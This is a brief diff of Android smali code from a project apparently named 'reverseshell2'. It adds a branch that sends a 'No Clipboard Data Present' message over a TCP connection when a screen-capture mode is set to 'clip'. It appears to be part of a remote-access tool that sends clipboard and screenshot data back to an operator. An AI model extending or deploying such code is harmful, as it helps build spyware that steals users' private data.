@@ -48,8 +48,24 @@
 
     sget-object v1, Lcom/example/reverseshell2/tcpConnection;->out:Ljava/io/OutputStream;
 
+    const-string v2, "clip"
+
+    sget-object v3, Lcom/example/reverseshell2/screenCapture;->mode:Ljava/lang/String;
+
+    invoke-virtual {v2, v3}, Ljava/lang/String;->equals(Ljava/lang/Object;)Z
+
+    move-result v2
+
+    if-eqz v2, :cond_shot_msg
+
+    const-string v2, "No Clipboard Data Present\n"
+
+    goto :cond_have_msg
+
+    :cond_shot_msg
     const-string v2, "END123\n"
 
+    :cond_have_msg
     const-string v3, "UTF-8"
 
     invoke-virtual {v2, v3}, Ljava/lang/String;->getBytes(Ljava/lang/String;)[B
